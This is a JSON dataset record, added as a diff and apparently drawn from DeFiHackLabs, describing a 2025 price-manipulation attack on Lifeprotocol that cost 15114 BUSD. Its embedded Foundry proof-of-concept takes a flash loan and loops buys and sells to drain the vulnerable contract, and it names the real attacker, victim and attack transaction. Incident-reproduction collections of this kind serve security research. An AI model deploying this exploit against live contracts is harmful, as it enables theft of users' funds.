@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20250426_lifeprotocol",
+  "slug": "lifeprotocol_oraclemanipulat",
+  "vuln_type": "Oracle-Manipulation",
+  "protocol_name": "Lifeprotocol",
+  "attack_date": "2025-04-26",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Lifeprotocol - Price Manipulation - Lost: 15114 BUSD - Lost: 15114 BUSD",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : 15114 BUSD\n// Attacker : https://bscscan.com/address/0x3026C464d3Bd6Ef0CeD0D49e80f171b58176Ce32\n// Attack Contract : https://bscscan.com/address/0xF6Cee497DFE95A04FAa26F3138F9244a4d92f942\n// Vulnerable Contract : https://bscscan.com/address/0x42e2773508e2ae8ff9434bea599812e28449e2cd\n// Attack Tx : https://bscscan.com/tx/0x487fb71e3d2574e747c67a45971ec3966d275d0069d4f9da6d43901401f8f3c0\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0x42e2773508e2ae8ff9434bea599812e28449e2cd#code\n\n// @Analysis\n// Post-mortem :  \n// Twitter Guy :  \n// Hacking God :  \n\naddress constant LifeProtocolContract = 0x42e2773508e2AE8fF9434BEA599812e28449e2Cd;\naddress constant dpp = 0x6098A5638d8D7e9Ed2f952d35B2b67c34EC6B476;\naddress constant busd = 0x55d398326f99059fF775485246999027B3197955;\naddress constant lifeToken = 0x19B2834f99Fb9eB4164CB5b49046Ec207F894197;\n\ncontract LifeProtocol_exp is Test {\n    uint256 public quoteAmount = 110000 * 1e18;\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 48703546 - 1);\n        IFS(busd).approve(LifeProtocolContract, quoteAmount);\n        IFS(lifeToken).approve(LifeProtocolContract, quoteAmount);\n    }\n\n    function testExploit() public {\n        IFS(dpp).flashLoan(0, quoteAmount, address(this), abi.encodePacked(uint256(1)));\n        console2.log(\"Profit:\", IFS(busd).balanceOf(address(this)) / 1e18, 'BUSD');\n    }\n\n    function DPPFlashLoanCall(\n        address sender,\n        uint256 baseAmount,\n        uint256 quoteAmount,\n        bytes calldata data\n    ) public {\n        for(uint256 i=0; i<53; i++) {\n            IFS(LifeProtocolContract).buy(1000 * 1e18);\n        }\n        \n        for(uint256 i=0; i<53; i++) {\n            IFS(LifeProtocolContract).sell(1000 * 1e18);\n        }\n        IFS(busd).transfer(dpp, quoteAmount);\n    }\n}\n\ninterface IFS is IERC20 {\n    function flashLoan(\n        uint256 baseAmount,\n        uint256 quoteAmount,\n        address assetTo,\n        bytes calldata data\n    ) external;\n\n    function balanceOf(address owner) external view returns (uint256);\n\n    function buy(uint256 lifeTokenAmount) external;\n\n    function sell(uint256 amount) external;\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2025-04/Lifeprotocol_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "15114 BUSD"
+  }
+}
